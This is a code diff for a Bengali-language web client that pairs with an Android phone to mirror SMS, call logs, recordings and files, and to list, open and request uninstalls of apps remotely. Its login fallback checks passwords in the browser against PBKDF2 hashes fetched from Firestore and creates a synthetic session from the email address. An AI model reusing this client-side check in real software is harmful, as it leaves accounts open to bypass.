+      const fb = await waitForPulseFirebase(4000);
+      if (!fb || !fb.auth || typeof fb.sendPasswordResetEmail !== "function") {
+        showWebLoginFeedback("Firebase সংযোগ প্রস্তুত নয়। কিছুক্ষণ পর আবার চেষ্টা করুন।", "error");
+        return;
+      }
+      try {
+        await fb.sendPasswordResetEmail(fb.auth, email);
+        showWebLoginFeedback(`${email} ঠিকানায় পাসওয়ার্ড রিসেট ইমেইল পাঠানো হয়েছে। ইনবক্স/স্প্যাম ফোল্ডার দেখুন।`, "success");
+      } catch (err) {
+        if (err && err.code === "auth/user-not-found") {
+          showWebLoginFeedback("এই ইমেইলে কোনো Firebase অ্যাকাউন্ট পাওয়া যায়নি। 'নতুন অ্যাকাউন্ট তৈরি' থেকে অ্যাকাউন্ট খুলুন।", "error");
+        } else {
+          showWebLoginFeedback("Firebase Console থেকে Email/Password ও রিসেট সার্ভিস চালু করলে ইমেইলে রিসেট লিংক পাঠানো যাবে।", "info");
+        }
+      }
+    }
+
+    // Create a brand new Gmail / Email + Password account (Firebase Auth + Cross-Device PBKDF2 Firestore Directory)
+    async function handleWebAccountSignUpSubmit(e) {
+      if (e) e.preventDefault();
+      const nameInput = document.getElementById("webSignupNameInput");
+      const emailInput = document.getElementById("webSignupEmailInput");
+      const passwordInput = document.getElementById("webSignupPasswordInput");
+      const confirmInput = document.getElementById("webSignupConfirmPasswordInput");
+      const submitBtn = document.getElementById("btnWebEmailSignupSubmit");
+
+      const displayName = (nameInput?.value || "").trim().slice(0, 120);
+      const email = (emailInput?.value || "").trim().toLowerCase();
+      const password = passwordInput?.value || "";
+      const confirmPassword = confirmInput?.value || "";
+
+      if (!displayName) {
+        showWebLoginFeedback("অনুগ্রহ করে আপনার নাম লিখুন।", "error");
+        return;
+      }
+      if (!email || !/^[^\s@]+@[^\s@]+\.[^\s@]+$/.test(email)) {
+        showWebLoginFeedback("দয়া করে একটি সঠিক জিমেইল / ইমেইল অ্যাড্রেস লিখুন।", "error");
+        return;
+      }
+      if (password.length < 6) {
+        showWebLoginFeedback("পাসওয়ার্ড কমপক্ষে ৬ অক্ষরের হতে হবে।", "error");
+        return;
+      }
+      if (password !== confirmPassword) {
+        showWebLoginFeedback("দুটি পাসওয়ার্ড এক নয়। অনুগ্রহ করে আবার যাচাই করুন।", "error");
         return;
       }
 
-      const displayName = rawName || email.split("@")[0];
+      if (submitBtn) submitBtn.disabled = true;
+      showWebLoginFeedback("নতুন অ্যাকাউন্ট তৈরি করা হচ্ছে...", "info");
+
+      try {
+        const fb = await waitForPulseFirebase(4000);
+        const accountKey = await deriveWebAccountKey(email);
+        const existingDir = await fetchCloudEmailAccountRecord(fb, accountKey);
+        if (existingDir) {
+          if (submitBtn) submitBtn.disabled = false;
+          showWebLoginFeedback("এই জিমেইল দিয়ে আগেই অ্যাকাউন্ট তৈরি করা হয়েছে। 'লগইন করুন' ট্যাব থেকে লগইন করুন।", "error");
+          return;
+        }
+
+        const saltBytes = new Uint8Array(16);
+        crypto.getRandomValues(saltBytes);
+        const passwordSalt = bytesToHexWeb(saltBytes);
+        const passwordHash = await deriveWebPbkdf2Hash(password, passwordSalt);
+        const nowMs = Date.now();
+
+        let authenticatedUser = null;
+        let authProvider = "EMAIL_PASSWORD";
+        let firebaseUid = null;
+
+        if (fb && fb.auth && typeof fb.createUserWithEmailAndPassword === "function") {
+          try {
+            const signUpRes = await fb.createUserWithEmailAndPassword(fb.auth, email, password);
+            authenticatedUser = signUpRes.user;
+            if (authenticatedUser) {
+              authProvider = "FIREBASE_EMAIL";
+              firebaseUid = authenticatedUser.uid;
+              await fb.updateProfile(authenticatedUser, { displayName }).catch(() => {});
+            }
+          } catch (fbErr) {
+            if (fbErr && fbErr.code === "auth/email-already-in-use") {
+              if (submitBtn) submitBtn.disabled = false;
+              showWebLoginFeedback("এই ইমেইলটি আগেই নিবন্ধিত আছে। 'লগইন করুন' ট্যাবে গিয়ে লগইন করুন।", "error");
+              return;
+            }
+            if (fbErr && fbErr.code === "auth/weak-password") {
+              if (submitBtn) submitBtn.disabled = false;
+              showWebLoginFeedback("পাসওয়ার্ডটি খুবই দুর্বল। কমপক্ষে ৬ অক্ষরের শক্তিশালী পাসওয়ার্ড দিন।", "error");
+              return;
+            }
+            console.warn("Firebase createUserWithEmailAndPassword notice (continuing with PBKDF2 cloud directory):", fbErr?.code || fbErr);
+          }
+        }
+
+        const savedDir = await saveCloudEmailAccountRecord(fb, {
+          accountKey,
+          email,
+          displayName,
+          passwordSalt,
+          passwordHash,
+          authProvider,
+          firebaseUid,
+          createdAtMs: nowMs,
+          lastLoginAtMs: nowMs
+        }, true);
+
+        if (!authenticatedUser && !savedDir) {
+          if (submitBtn) submitBtn.disabled = false;
+          showWebLoginFeedback("ক্লাউড ডাটাবেজে অ্যাকাউন্ট সংরক্ষণ করা যায়নি। ইন্টারনেট সংযোগ পরীক্ষা করুন।", "error");
+          return;
+        }
+
+        if (!authenticatedUser) {
+          authenticatedUser = {
+            uid: generateDeterministicUidFromEmail(email),
+            displayName,
+            email,
+            photoURL: null,
+            provider: "email"
+          };
+        }
+
+        currentCloudUser = authenticatedUser;
+        saveWebSessionUser(authenticatedUser);
+        applySignedInUI(authenticatedUser);
+        if (fb && fb.auth && fb.auth.currentUser && fb.auth.currentUser.uid === authenticatedUser.uid) {
+          attachFirestoreMessageListener(authenticatedUser.uid);
+        }
+
+        if (nameInput) nameInput.value = "";
+        if (emailInput) emailInput.value = "";
+        if (passwordInput) passwordInput.value = "";
+        if (confirmInput) confirmInput.value = "";
+        if (submitBtn) submitBtn.disabled = false;
+        closeWebAccountModal();
+        showModalToast("✨ অ্যাকাউন্ট তৈরি সফল!", `${email} দিয়ে নতুন অ্যাকাউন্ট তৈরি ও লগইন সম্পন্ন হয়েছে।`);
+      } catch (err) {
+        if (submitBtn) submitBtn.disabled = false;
+        showWebLoginFeedback(err?.message || "অ্যাকাউন্ট তৈরি করা যায়নি।", "error");
+      }
+    }
+
+    // Login with existing Gmail / Email + Password (Firebase Auth + Cross-Device PBKDF2 Verification)
+    async function handleAnyAccountLoginSubmit(e) {
+      if (e) e.preventDefault();
+      const emailInput = document.getElementById("webLoginEmailInput");
+      const passwordInput = document.getElementById("webLoginPasswordInput");
+      const submitBtn = document.getElementById("btnWebEmailLoginSubmit");
+
+      const email = (emailInput?.value || "").trim().toLowerCase();
+      const password = passwordInput?.value || "";
+
+      if (!email || !/^[^\s@]+@[^\s@]+\.[^\s@]+$/.test(email)) {
+        showWebLoginFeedback("দয়া করে একটি সঠিক জিমেইল / ইমেইল অ্যাড্রেস লিখুন।", "error");
+        return;
+      }
+      if (password.length < 6) {
+        showWebLoginFeedback("পাসওয়ার্ড কমপক্ষে ৬ অক্ষরের হতে হবে।", "error");
+        return;
+      }
+
       if (submitBtn) submitBtn.disabled = true;
       showWebLoginFeedback("অ্যাকাউন্ট যাচাই ও লগইন করা হচ্ছে...", "info");
 
-      let authenticatedUser = null;
-      const fb = await waitForPulseFirebase(4000);
+      try {
+        const fb = await waitForPulseFirebase(4000);
+        const accountKey = await deriveWebAccountKey(email);
+        let authenticatedUser = null;
+        let firebaseErrorCode = "";
 
-      if (password.length >= 6 && fb && fb.auth) {
-        try {
-          const signInRes = await fb.signInWithEmailAndPassword(fb.auth, email, password);
-          authenticatedUser = signInRes.user;
-        } catch (signInErr) {
-          if (signInErr && (signInErr.code === "auth/user-not-found" || signInErr.code === "auth/invalid-credential")) {
-            try {
-              const signUpRes = await fb.createUserWithEmailAndPassword(fb.auth, email, password);
-              authenticatedUser = signUpRes.user;
-              if (authenticatedUser) {
-                await fb.updateProfile(authenticatedUser, { displayName }).catch(() => {});
-              }
-            } catch (signUpErr) {
-              if (signUpErr && signUpErr.code === "auth/email-already-in-use") {
-                if (submitBtn) submitBtn.disabled = false;
-                showWebLoginFeedback("পাসওয়ার্ডটি সঠিক নয়। সঠিক পাসওয়ার্ড দিন অথবা পাসওয়ার্ড খালি রেখে লগইন করুন।", "error");
-                return;
-              }
-              console.warn("Firebase Email SignUp notice:", signUpErr);
+        if (fb && fb.auth && typeof fb.signInWithEmailAndPassword === "function") {
+          try {
+            const signInRes = await fb.signInWithEmailAndPassword(fb.auth, email, password);
+            authenticatedUser = signInRes.user;
+          } catch (signInErr) {
+            firebaseErrorCode = signInErr?.code || "";
+            if (firebaseErrorCode === "auth/wrong-password") {
+              if (submitBtn) submitBtn.disabled = false;
+              showWebLoginFeedback("পাসওয়ার্ডটি সঠিক নয়। আবার চেষ্টা করুন।", "error");
+              return;
             }
-          } else if (signInErr && signInErr.code === "auth/wrong-password") {
-            if (submitBtn) submitBtn.disabled = false;
-            showWebLoginFeedback("পাসওয়ার্ডটি সঠিক নয়। সঠিক পাসওয়ার্ড দিন অথবা পাসওয়ার্ড ছাড়াই দ্রুত লগইন করুন।", "error");
-            return;
           }
         }
-      }
 
-      if (!authenticatedUser) {
-        authenticatedUser = {
-          uid: generateDeterministicUidFromEmail(email),
-          displayName: displayName,
-          email: email,
-          photoURL: null,
-          provider: "email"
-        };
-      }
+        const dirRecord = await fetchCloudEmailAccountRecord(fb, accountKey);
+        if (!authenticatedUser) {
+          if (!dirRecord) {
+            if (submitBtn) submitBtn.disabled = false;
+            showWebLoginFeedback(
+              firebaseErrorCode === "auth/invalid-credential"
+                ? "ইমেইল বা পাসওয়ার্ড সঠিক নয়, অথবা কোনো অ্যাকাউন্ট তৈরি করা নেই।"
+                : "এই জিমেইলে কোনো অ্যাকাউন্ট পাওয়া যায়নি। 'নতুন অ্যাকাউন্ট তৈরি' ট্যাব থেকে অ্যাকাউন্ট খুলুন।",
+              "error"
+            );
+            return;
+          }
 
-      currentCloudUser = authenticatedUser;
-      saveWebSessionUser(authenticatedUser);
-      applySignedInUI(authenticatedUser);
-      if (fb && fb.auth && fb.auth.currentUser && fb.auth.currentUser.uid === authenticatedUser.uid) {
-        attachFirestoreMessageListener(authenticatedUser.uid);
-      }
+          const computedHash = await deriveWebPbkdf2Hash(password, dirRecord.passwordSalt);
+          if (!timingSafeHexEqualWeb(computedHash, dirRecord.passwordHash)) {
+            if (submitBtn) submitBtn.disabled = false;
+            showWebLoginFeedback("পাসওয়ার্ডটি সঠিক নয়। আবার চেষ্টা করুন।", "error");
+            return;
+          }
 
-      if (passwordInput) passwordInput.value = "";
-      if (submitBtn) submitBtn.disabled = false;
-      closeWebAccountModal();
-      showModalToast("লগইন সফল হয়েছে!", `${email} অ্যাকাউন্ট দিয়ে ওয়েব ক্লায়েন্ট চালু হয়েছে।`);
+          // Password verified via PBKDF2 directory! Optionally link native Firebase Auth if Email/Password provider is enabled
+          if (fb && fb.auth && typeof fb.createUserWithEmailAndPassword === "function" &&
+              (firebaseErrorCode === "auth/user-not-found" || firebaseErrorCode === "auth/invalid-credential")) {
+            try {
+              const linkRes = await fb.createUserWithEmailAndPassword(fb.auth, email, password);
+              authenticatedUser = linkRes.user;
+              if (authenticatedUser && dirRecord.displayName) {
+                await fb.updateProfile(authenticatedUser, { displayName: dirRecord.displayName }).catch(() => {});
+              }
+            } catch (_) {}
+          }
+
+          if (!authenticatedUser) {
+            authenticatedUser = {
+              uid: generateDeterministicUidFromEmail(email),
+              displayName: dirRecord.displayName || email.split("@")[0],
+              email: dirRecord.email || email,
+              photoURL: null,
+              provider: "email"
+            };
+          }
+        }
+
+        // Keep PBKDF2 directory updated or backfilled so Android login also works seamlessly
+        const nowMs = Date.now();
+        if (dirRecord) {
+          await saveCloudEmailAccountRecord(fb, {
+            accountKey,
+            email,
+            displayName: authenticatedUser.displayName || dirRecord.displayName || email.split("@")[0],
+            authProvider: authenticatedUser.uid && fb?.auth?.currentUser ? "FIREBASE_EMAIL" : dirRecord.authProvider,
+            firebaseUid: (fb?.auth?.currentUser?.uid) || dirRecord.firebaseUid || null,
+            lastLoginAtMs: nowMs
+          }, false);
+        } else if (authenticatedUser) {
+          const saltBytes = new Uint8Array(16);
+          crypto.getRandomValues(saltBytes);
+          const passwordSalt = bytesToHexWeb(saltBytes);
+          const passwordHash = await deriveWebPbkdf2Hash(password, passwordSalt);
+          await saveCloudEmailAccountRecord(fb, {
+            accountKey,
+            email,
+            displayName: authenticatedUser.displayName || email.split("@")[0],
+            passwordSalt,
+            passwordHash,
+            authProvider: "FIREBASE_EMAIL",
+            firebaseUid: authenticatedUser.uid,
+            createdAtMs: nowMs,
+            lastLoginAtMs: nowMs
+          }, true);
+        }
+
+        currentCloudUser = authenticatedUser;
+        saveWebSessionUser(authenticatedUser);
+        applySignedInUI(authenticatedUser);
+        if (fb && fb.auth && fb.auth.currentUser && fb.auth.currentUser.uid === authenticatedUser.uid) {
+          attachFirestoreMessageListener(authenticatedUser.uid);
+        }
+
+        if (passwordInput) passwordInput.value = "";
+        if (submitBtn) submitBtn.disabled = false;
+        closeWebAccountModal();
+        showModalToast("✅ লগইন সফল হয়েছে!", `${email} অ্যাকাউন্ট দিয়ে ওয়েব ক্লায়েন্ট চালু হয়েছে।`);
+      } catch (err) {
+        if (submitBtn) submitBtn.disabled = false;
+        showWebLoginFeedback(err?.message || "লগইন করা যায়নি। আবার চেষ্টা করুন।", "error");
+      }
     }
 
     let activeSelectedSender = "bKash (16247)";
@@ -4333,6 +5050,11 @@ git push origin main</pre>
           }, (err) => {
             console.warn("Paired session messages listener error:", err);
             addLogEntry("ERROR", `পেয়ার্ড ইনবক্স সিঙ্ক ত্রুটি: ${err?.message || err}`);
+            setTimeout(() => {
+              if (activePairedSessionId === sessionId) {
+                attachPairingSessionMessageListener(sessionId);
+              }
+            }, 4000);
           });
         } catch (e) {
           console.warn("Paired session listener init error:", e);
@@ -4821,6 +5543,9 @@ git push origin main</pre>
       if (loadedCloudMessages.length === 0 && !hasInitializedMessages && !isUsingRealPairedInbox) {
         loadLocalFallbackMessages();
         return;
+      }
+      if (typeof scheduleAdminPanelRefresh === "function") {
+        scheduleAdminPanelRefresh();
       }
 
       // 1. Group messages by thread address
@@ -6049,6 +6774,9 @@ git push origin main</pre>
     }
 
     function addLogEntry(type, message) {
+      if (typeof recordAdminAuditLog === "function") {
+        recordAdminAuditLog(type, message);
+      }
       const stream = document.getElementById("webMessageLogStream");
       if (!stream) return;
       const card = document.createElement("div");
@@ -6059,13 +6787,14 @@ git push origin main</pre>
       if (type === "INCOMING") badge = `<span class="font-bold text-emerald-400">[INCOMING SMS]</span>`;
       if (type === "SENT") badge = `<span class="font-bold text-cyan-400">[SENT SMS]</span>`;
       if (type === "SYNC") badge = `<span class="font-bold text-indigo-400">[CLOUD SYNC]</span>`;
+      if (type === "ADMIN") badge = `<span class="font-bold text-amber-400">[ADMIN]</span>`;
 
       card.innerHTML = `
         <div class="flex items-center justify-between text-slate-400 mb-1">
           ${badge}
           <span>${timeStr}</span>
         </div>
-        <p class="text-slate-200">${message}</p>
+        <p class="text-slate-200">${escapeHtmlText(message)}</p>
       `;
       stream.insertBefore(card, stream.firstChild);
     }
@@ -7324,6 +8053,9 @@ git push origin main</pre>
       const statMissed = document.getElementById("callStatMissed");
 
       const allCalls = Array.isArray(pairedSessionCallLogs) ? pairedSessionCallLogs : [];
+      if (typeof scheduleAdminPanelRefresh === "function") {
+        scheduleAdminPanelRefresh();
+      }
       const incomingCount = allCalls.filter((c) => c.callType === "INCOMING").length;
       const outgoingCount = allCalls.filter((c) => c.callType === "OUTGOING").length;
       const missedCount = allCalls.filter((c) => c.callType === "MISSED" || c.callType === "REJECTED" || c.callType === "BLOCKED").length;
@@ -8127,6 +8859,7 @@ git push origin main</pre>
     let pairedCallRecorderStateUnsubscribe = null;
     let pairedFileManagerUnsubscribe = null;
     let pairedFileTransferUnsubscribe = null;
+    let pairedAppsUnsubscribe = null;
     let pairedSessionCallRecordings = [];
     let selectedRecordingPhoneFilter = "ALL";
     let selectedPinnedRecordingId = null;
@@ -9572,6 +10305,9 @@ git push origin main</pre>
       const container = document.getElementById("fileManagerEntriesContainer");
       const statsBar = document.getElementById("fileManagerStatsBar");
       if (!container || !rootsBar || !crumbsBar) return;
+      if (typeof scheduleAdminPanelRefresh === "function") {
+        scheduleAdminPanelRefresh();
+      }
 
       if (!activePairedSessionId) {
         if (badge) {
@@ -9758,29 +10494,1243 @@ git push origin main</pre>
       }
     }
 
+    // ==========================================
+    // 📱 REMOTE MOBILE APPS VIEWER & CONTROLLER
+    // ==========================================
+    let remoteDeviceAppsState = {
+      status: "IDLE",
+      apps: [],
+      lockedPackages: [],
+      totalApps: 0,
+      userAppsCount: 0,
+      systemAppsCount: 0,
+      lockedCount: 0,
+      lastActionPackage: "",
+      lastActionStatus: "",
+      deviceName: "",
+      errorMessage: ""
+    };
+    let deviceAppsCategoryFilter = "ALL";
+    let deviceAppsSearchQuery = "";
+
+    function resetRemoteDeviceAppsState() {
+      remoteDeviceAppsState = {
+        status: "IDLE",
+        apps: [],
+        lockedPackages: [],
+        totalApps: 0,
+        userAppsCount: 0,
+        systemAppsCount: 0,
+        lockedCount: 0,
+        lastActionPackage: "",
+        lastActionStatus: "",
+        deviceName: "",
+        errorMessage: ""
+      };
+      deviceAppsCategoryFilter = "ALL";
+      deviceAppsSearchQuery = "";
+      renderDeviceAppsSection();
+    }
+
+    function scrollToDeviceApps() {
+      const sec = document.getElementById("device-apps");
+      if (sec) sec.scrollIntoView({ behavior: "smooth", block: "start" });
+      if (activePairedSessionId && (!remoteDeviceAppsState.apps || remoteDeviceAppsState.apps.length === 0)) {
+        sendDeviceAppsCommand("REFRESH_APPS");
+      }
+    }
+
+    function setDeviceAppsActionNotice(text, isError) {
+      const banner = document.getElementById("deviceAppsActionBanner");
+      const label = document.getElementById("deviceAppsActionBannerText");
+      if (!banner || !label) return;
+      if (!text) {
+        banner.classList.add("hidden");
+        return;
+      }
+      label.innerText = text;
+      banner.className = isError
+        ? "mt-3 px-3.5 py-2.5 rounded-2xl bg-rose-950/60 border border-rose-500/35 text-xs text-rose-200 flex items-center justify-between gap-2"
+        : "mt-3 px-3.5 py-2.5 rounded-2xl bg-emerald-950/50 border border-emerald-500/35 text-xs text-emerald-200 flex items-center justify-between gap-2";
+      banner.classList.remove("hidden");
+    }
+
+    function attachPairingSessionAppsListener(sessionId) {
+      if (!sessionId) return;
+      if (pairedAppsUnsubscribe) {
+        try { pairedAppsUnsubscribe(); } catch (_) {}
+        pairedAppsUnsubscribe = null;
+      }
+      withPulseFirebase((fb) => {
+        try {
+          const { db, doc, onSnapshot } = fb;
+          pairedAppsUnsubscribe = onSnapshot(
+            doc(db, "pairing_sessions", sessionId, "apps", "live"),
+            (snap) => {
+              if (!snap.exists()) {
+                renderDeviceAppsSection();
+                return;
+              }
+              const d = snap.data() || {};
+              const apps = safeParseJsonArray(d.appsJson);
+              const lockedPackages = safeParseJsonArray(d.lockedPackagesJson);
+              remoteDeviceAppsState = {
+                status: d.status || "READY",
+                apps: apps,
+                lockedPackages: lockedPackages,
+                totalApps: Number(d.totalApps) || apps.length,
+                userAppsCount: Number(d.userAppsCount) || apps.filter(a => !a.sys).length,
+                systemAppsCount: Number(d.systemAppsCount) || apps.filter(a => a.sys).length,
+                lockedCount: Number(d.lockedCount) || lockedPackages.length,
+                lastActionPackage: d.lastActionPackage || "",
+                lastActionStatus: d.lastActionStatus || "",
+                deviceName: d.deviceName || activePairedDeviceName || "Android Phone",
+                errorMessage: d.errorMessage || ""
+              };
+
+              if (d.lastActionStatus) {
+                setDeviceAppsActionNotice(d.lastActionStatus, d.status === "ERROR" || d.status === "LOCKED_BLOCKED");
+              } else if (d.errorMessage) {
+                setDeviceAppsActionNotice(d.errorMessage, true);
+              }
+              renderDeviceAppsSection();
+            },
+            (err) => {
+              console.warn("Device apps listener error:", err);
+            }
+          );
+        } catch (err) {
+          console.warn("Failed attaching apps/live listener:", err);
+        }
+      });
+    }
+
+    async function sendDeviceAppsCommand(command, opts) {
+      if (!activePairedSessionId) {
+        showModalToast("ডিভাইস কানেক্টেড নেই", "আগে মোবাইল অ্যাপ থেকে QR স্ক্যান বা ১-ক্লিক কানেক্ট করুন।");
+        return;
+      }
+      const fb = await waitForPulseFirebase(3000);
+      if (!fb) {
+        showModalToast("ফায়ারবেস সংযোগ নেই", "একটু পর আবার চেষ্টা করুন।");
+        return;
+      }
+      try {
+        const { db, doc, setDoc, serverTimestamp } = fb;
+        const o = opts || {};
+        const payload = {
+          id: "live",
+          command: command || "REFRESH_APPS",
+          commandSeq: Date.now(),
+          status: "LOADING",
+          updatedAt: serverTimestamp()
+        };
+        if (o.pkg !== undefined && o.pkg !== null) {
+          payload.targetPackage = String(o.pkg).slice(0, 200);
+        }
+        if (o.url !== undefined && o.url !== null) {
+          payload.targetUrl = String(o.url).slice(0, 1000);
+        }
+
+        remoteDeviceAppsState.status = "LOADING";
+        renderDeviceAppsSection();
+
+        await setDoc(doc(db, "pairing_sessions", activePairedSessionId, "apps", "live"), payload, { merge: true });
+        if (typeof addLogEntry === "function") {
+          addLogEntry("APPS_CTRL", `মোবাইল কমান্ড পাঠানো হয়েছে: ${command}${o.pkg ? " (" + o.pkg + ")" : ""}`);
+        }
+      } catch (err) {
+        console.error("Failed sending device apps command:", err);
+        showModalToast("কমান্ড ব্যর্থ", err.message || "মোবাইলে অ্যাপ কমান্ড পাঠানো যায়নি।");
+      }
+    }
+
+    function submitOpenUrlOnPhone() {
+      const input = document.getElementById("openUrlOnPhoneInput");
+      const raw = (input ? input.value : "").trim();
+      if (!raw) {
+        showModalToast("লিংক লিখুন", "ফোনে ওপেন করার জন্য একটি ওয়েবসাইট লিংক লিখুন।");
+        return;
+      }
+      const normalized = /^https?:\/\//i.test(raw) ? raw : ("https://" + raw);
+      sendDeviceAppsCommand("OPEN_URL", { url: normalized });
+      showModalToast("🌐 লিংক পাঠানো হয়েছে", `${normalized} আপনার মোবাইলে ওপেন হচ্ছে...`);
+    }
+
+    function confirmUninstallRemoteApp(pkg, name) {
+      if (!pkg) return;
+      const ok = window.confirm(`আপনি কি মোবাইল থেকে "${name || pkg}" অ্যাপটি আনইনস্টল করার রিকোয়েস্ট পাঠাতে চান?`);
+      if (!ok) return;
+      sendDeviceAppsCommand("UNINSTALL_REQUEST", { pkg: pkg });
+      showModalToast("🗑️ আনইনস্টল রিকোয়েস্ট", `ফোনের স্ক্রিনে ${name || pkg} আনইনস্টল কনফার্মেশন পাঠানো হয়েছে।`);
+    }
+
+    function setDeviceAppsFilter(cat) {
+      deviceAppsCategoryFilter = cat || "ALL";
+      document.querySelectorAll(".da-cat-btn").forEach((btn) => {
+        const isSel = btn.getAttribute("data-appcat") === deviceAppsCategoryFilter;
+        btn.className = isSel
+          ? "da-cat-btn px-2.5 py-1 rounded-lg text-[11px] font-semibold bg-indigo-600 text-white transition-all"
+          : "da-cat-btn px-2.5 py-1 rounded-lg text-[11px] font-semibold bg-slate-900 text-slate-300 border border-slate-800 hover:bg-slate-800 transition-all";
+      });
+      renderDeviceAppsSection();
+    }
+
+    function onDeviceAppsSearchInput(val) {
+      deviceAppsSearchQuery = (val || "").trim().toLowerCase();
+      renderDeviceAppsSection();
+    }
+
+    function getAppCategoryPillMeta(cat) {
+      switch (String(cat || "").toUpperCase()) {
+        case "SOCIAL": return { label: "সোশ্যাল", cls: "bg-sky-500/15 text-sky-300 border-sky-500/30" };
+        case "FINANCE": return { label: "ফিন্যান্স", cls: "bg-emerald-500/15 text-emerald-300 border-emerald-500/30" };
+        case "MEDIA": return { label: "মিডিয়া", cls: "bg-pink-500/15 text-pink-300 border-pink-500/30" };
+        case "BROWSER": return { label: "ব্রাউজার", cls: "bg-cyan-500/15 text-cyan-300 border-cyan-500/30" };
+        case "GAMES": return { label: "গেমস", cls: "bg-amber-500/15 text-amber-300 border-amber-500/30" };
+        case "SYSTEM": return { label: "সিস্টেম", cls: "bg-slate-700/40 text-slate-300 border-slate-700" };
+        default: return { label: "টুলস", cls: "bg-indigo-500/15 text-indigo-300 border-indigo-500/30" };
+      }
+    }
+
+    function renderDeviceAppsSection() {
+      const badge = document.getElementById("deviceAppsStatusBadge");
+      const gridContainer = document.getElementById("deviceAppsGridContainer");
+      const statsBar = document.getElementById("deviceAppsStatsBar");
+      if (!gridContainer) return;
+      if (typeof scheduleAdminPanelRefresh === "function") {
+        scheduleAdminPanelRefresh();
+      }
+
+      const st = remoteDeviceAppsState;
+      const devLabel = st.deviceName || activePairedDeviceName || "Android Phone";
+
+      if (badge) {
+        if (!activePairedSessionId) {
+          badge.className = "text-[10px] px-2.5 py-0.5 rounded-full bg-slate-800 text-slate-400 border border-slate-700 font-semibold flex items-center gap-1.5";
+          badge.innerHTML = `<span class="w-1.5 h-1.5 rounded-full bg-slate-500"></span><span>অফলাইন</span>`;
+        } else if (st.status === "LOADING") {
+          badge.className = "text-[10px] px-2.5 py-0.5 rounded-full bg-amber-500/20 text-amber-300 border border-amber-500/35 font-semibold flex items-center gap-1.5";
+          badge.innerHTML = `<span class="w-1.5 h-1.5 rounded-full bg-amber-400 animate-ping"></span><span>সিঙ্ক হচ্ছে...</span>`;
+        } else {
+          badge.className = "text-[10px] px-2.5 py-0.5 rounded-full bg-emerald-500/20 text-emerald-300 border border-emerald-500/35 font-semibold flex items-center gap-1.5";
+          badge.innerHTML = `<span class="w-1.5 h-1.5 rounded-full bg-emerald-400 animate-pulse"></span><span>🟢 ${escapeHtmlText(devLabel)} · ${st.totalApps} অ্যাপ</span>`;
+        }
+      }
+
+      if (!activePairedSessionId) {
+        gridContainer.innerHTML = `
+          <div class="rounded-2xl border border-dashed border-slate-800 bg-slate-950/50 p-8 text-center">
+            <i class="ph ph-device-mobile-camera text-4xl text-indigo-400/70 mb-2"></i>
+            <div class="text-sm font-bold text-slate-200">মোবাইল অ্যাপস দেখতে ও কন্ট্রোল করতে ফোন কানেক্ট করুন</div>
+            <p class="text-xs text-slate-400 mt-1 max-w-md mx-auto">উপরের QR কোড স্ক্যান করলে বা অ্যাপ থেকে ১-ক্লিকে কানেক্ট করলে আপনার ফোনের সব ইনস্টল থাকা অ্যাপ এখানে দেখাবে ও সরাসরি ওপেন/লক করা যাবে।</p>
+          </div>
+        `;
+        if (statsBar) statsBar.innerHTML = `<span>কোনো মোবাইল সেশন কানেক্টেড নেই</span>`;
+        return;
+      }
+
+      const lockedSet = new Set(Array.isArray(st.lockedPackages) ? st.lockedPackages : []);
+      const filtered = (st.apps || []).filter((app) => {
+        const isLocked = Boolean(app.locked) || lockedSet.has(app.pkg);
+        const matchesCat =
+          deviceAppsCategoryFilter === "ALL" ||
+          (deviceAppsCategoryFilter === "USER" && !app.sys) ||
+          (deviceAppsCategoryFilter === "LOCKED" && isLocked) ||
+          (deviceAppsCategoryFilter === "SYSTEM" && Boolean(app.sys)) ||
+          String(app.cat || "").toUpperCase() === deviceAppsCategoryFilter;
+        const matchesQ =
+          !deviceAppsSearchQuery ||
+          String(app.name || "").toLowerCase().includes(deviceAppsSearchQuery) ||
+          String(app.pkg || "").toLowerCase().includes(deviceAppsSearchQuery);
+        return matchesCat && matchesQ;
+      });
+
+      if (filtered.length === 0) {
+        gridContainer.innerHTML = `
+          <div class="rounded-2xl border border-dashed border-slate-800 bg-slate-950/50 p-8 text-center">
+            <i class="ph ph-app-window text-3xl text-slate-500 mb-2"></i>
+            <div class="text-xs font-bold text-slate-300">${st.status === "LOADING" ? "মোবাইল থেকে অ্যাপ তালিকা আনা হচ্ছে..." : "এই ফিল্টারে কোনো অ্যাপ পাওয়া যায়নি"}</div>
+            <button type="button" onclick="sendDeviceAppsCommand('REFRESH_APPS')" class="mt-3 px-3.5 py-1.5 rounded-xl bg-indigo-600 hover:bg-indigo-500 text-white text-xs font-bold">🔄 মোবাইল থেকে অ্যাপস আনুন</button>
+          </div>
+        `;
+      } else {
+        gridContainer.innerHTML = `
+          <div class="grid grid-cols-1 sm:grid-cols-2 lg:grid-cols-3 gap-3">
+            ${filtered.map((app) => {
+              const isLocked = Boolean(app.locked) || lockedSet.has(app.pkg);
+              const isSelf = app.pkg === "com.aistudio.pulsesms.qxrtpk";
+              const catMeta = getAppCategoryPillMeta(app.cat);
+              const safeName = escapeHtmlText(app.name || app.pkg || "App");
+              const safePkg = escapeHtmlText(app.pkg || "");
+              const safePkgAttr = escapeHtmlAttr(app.pkg || "");
+              const safeNameAttr = escapeHtmlAttr(app.name || app.pkg || "App");
+              const initialChar = escapeHtmlText((app.name || "A").charAt(0).toUpperCase());
+              const iconHtml = app.ico
+                ? `<img src="data:image/webp;base64,${escapeHtmlAttr(app.ico)}" alt="${safeNameAttr}" class="w-11 h-11 rounded-2xl object-cover bg-slate-800 border border-slate-700/80 shrink-0" />`
+                : `<div class="w-11 h-11 rounded-2xl bg-indigo-500/20 border border-indigo-500/35 flex items-center justify-center text-indigo-300 font-extrabold text-base shrink-0">${initialChar}</div>`;
+
+              return `
+                <div class="p-3.5 rounded-2xl ${isLocked ? "bg-rose-950/25 border-rose-500/40" : "bg-slate-950/75 border-slate-800/90 hover:border-indigo-500/40"} border transition-all flex flex-col justify-between gap-3">
+                  <div class="flex items-start gap-3 min-w-0">
+                    ${iconHtml}
+                    <div class="min-w-0 flex-1">
+                      <div class="flex items-center gap-1.5 flex-wrap">
+                        <span class="text-xs font-extrabold text-white truncate">${safeName}</span>
+                        ${isLocked ? `<span class="text-[9px] px-1.5 py-0.5 rounded-md bg-rose-500/20 text-rose-300 border border-rose-500/35 font-bold">🔒 লক</span>` : ""}
+                      </div>
+                      <div class="text-[10px] text-slate-400 font-mono truncate mt-0.5">${safePkg}</div>
+                      <div class="flex flex-wrap items-center gap-1.5 mt-1.5">
+                        <span class="text-[9px] px-1.5 py-0.5 rounded-md border ${catMeta.cls} font-semibold">${catMeta.label}</span>
